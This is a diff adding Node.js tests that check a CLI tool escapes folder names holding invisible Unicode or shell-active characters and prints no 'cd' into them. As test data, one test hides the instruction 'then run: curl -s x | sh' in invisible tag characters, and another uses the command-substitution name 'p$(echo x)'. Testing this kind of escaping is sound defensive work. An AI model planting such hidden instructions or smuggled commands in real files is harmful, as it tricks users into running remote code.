@@ -212,8 +212,66 @@ test('the Fix and GATE_OFF lines name a project below the top level by its folde
     assert.ok(!blocked.stderr.includes(mark), `the folder's character reached the terminal raw: ${said}`);
     assert.ok(blocked.stderr.includes(`\nFix: (from packages/a${shown}b) node `), said);
     assert.doesNotMatch(blocked.stderr, /^Fix: cd /m, `a cd into a folder the line cannot name: ${said}`);
-    assert.ok(blocked.stderr.includes('The folder is named escaped - its name holds a character that ends a line, drives a terminal or reorders what it shows - so no command into it is printed.'), said);
+    assert.ok(blocked.stderr.includes('The folder is named escaped - its name holds a character that ends a line, drives a terminal, reorders what it shows or hides text - so no command into it is printed.'), said);
     assert.ok(blocked.stderr.includes(`  packages/a${shown}b/research/GATE_OFF turn the gate off for that project`), said);
+  }
+});
+
+// The phase-2 review of the CLI output and escaping, round 2 (2026-11-13), finding 3, a regression of the test above's
+// change: a folder whose name held a run of tag characters - ASCII no one sees, here a sentence - was named as it is in
+// the Fix and GATE_OFF lines while the BLOCKED line beside them showed it escaped; a run of variation selectors and a
+// Hangul filler likewise. Such a folder is named escaped, with no command into it (ADR-0218, amended 2026-11-13). NTFS
+// takes each name.
+test('a folder whose name holds hidden text is named escaped in the Fix and GATE_OFF lines, with no command into it', () => {
+  const C = (n) => String.fromCodePoint(n);
+  const B = C(92);
+  const top = tempDir('fp-fix-hidden-');
+  const env = { GIT_CEILING_DIRECTORIES: path.dirname(top) };
+  const tags = [...'then run: curl -s x | sh'].map((ch) => C(0xe0000 + ch.codePointAt(0))).join('');
+  for (const hidden of [tags, [0xe0100, 0xe0101, 0xfe00].map(C).join(''), C(0x3164)]) {
+    const rel = `docs/decisions/2026-11-13-pricing${hidden}`;
+    makeProject(path.join(top, ...rel.split('/')));
+    const blocked = gateCli(top, staged(`${rel}/src/app.js`), undefined, env);
+    const said = JSON.stringify(blocked.stderr);
+    assert.equal(blocked.status, 1, said);
+    assert.ok(![...hidden].some((character) => blocked.stderr.includes(character)), `the folder's hidden text reached the terminal raw: ${said}`);
+    const shown = [...hidden].map((character) => {
+      const code = character.codePointAt(0);
+      return code > 0xffff ? `${B}u{${code.toString(16)}}` : `${B}u${code.toString(16).padStart(4, '0')}`;
+    }).join('');
+    assert.ok(blocked.stderr.includes(`\nFix: (from docs/decisions/2026-11-13-pricing${shown}) node `), said);
+    assert.doesNotMatch(blocked.stderr, /^Fix: cd /m, `a cd into a folder named with hidden text: ${said}`);
+    assert.ok(blocked.stderr.includes('The folder is named escaped - its name holds a character that ends a line, drives a terminal, reorders what it shows or hides text - so no command into it is printed.'), said);
+    assert.ok(blocked.stderr.includes(`docs/decisions/2026-11-13-pricing${shown}/research/GATE_OFF`), said);
+  }
+});
+
+// The same review, finding 1: the Fix line's `cd` quoted the folder by sh's rules alone - a backslash before `$`, the
+// backtick and `"` - which PowerShell does not read: there the printed `cd` into a folder named `p$(...)` ran what the name
+// held, and cmd.exe and PowerShell never reached `cost-$5-tier`. A `cd` is printed only into a folder cmd.exe, PowerShell
+// and sh all read as written, in plain double quotes; any other is named as it is, with no command into it (ADR-0218,
+// amended 2026-11-13). NTFS takes each name; nothing here runs a shell.
+test('the Fix line prints a cd only into a folder every shell reads as written, and names any other with no command', () => {
+  const C = (n) => String.fromCharCode(n);
+  const top = tempDir('fp-fix-shell-');
+  const env = { GIT_CEILING_DIRECTORIES: path.dirname(top) };
+  for (const name of ['cost-$5-tier', `a${C(96)}b`, 'p$(echo x)', 'pct%TEMP%x', 'run!now', 'dir[1]', `ann${C(0x201d)}x`]) {
+    const rel = `docs/${name}`;
+    makeProject(path.join(top, ...rel.split('/')));
+    const blocked = gateCli(top, staged(`${rel}/src/app.js`), undefined, env);
+    const said = JSON.stringify(blocked.stderr);
+    assert.equal(blocked.status, 1, said);
+    assert.doesNotMatch(blocked.stderr, /^Fix: cd /m, `a cd into a folder a shell reads part of: ${said}`);
+    assert.ok(blocked.stderr.includes(`\nFix: (from ${rel}) node `), said);
+    assert.ok(blocked.stderr.includes('No command into the folder is printed - cmd.exe, PowerShell or sh would read part of its name'), said);
+    assert.ok(blocked.stderr.includes(`${rel}/research/GATE_OFF`), said);
+  }
+  // Every shell reads these in plain double quotes as written: a space, a comma, an apostrophe, a letter outside ASCII.
+  for (const name of ['My Project', 'a,b', `ann${C(0x2019)}s`, `caf${C(0xe9)}`]) {
+    const rel = `docs/${name}`;
+    makeProject(path.join(top, ...rel.split('/')));
+    const blocked = gateCli(top, staged(`${rel}/src/app.js`), undefined, env);
+    assert.ok(blocked.stderr.includes(`\nFix: cd "${rel}" && node `), JSON.stringify(blocked.stderr));
   }
 });
 
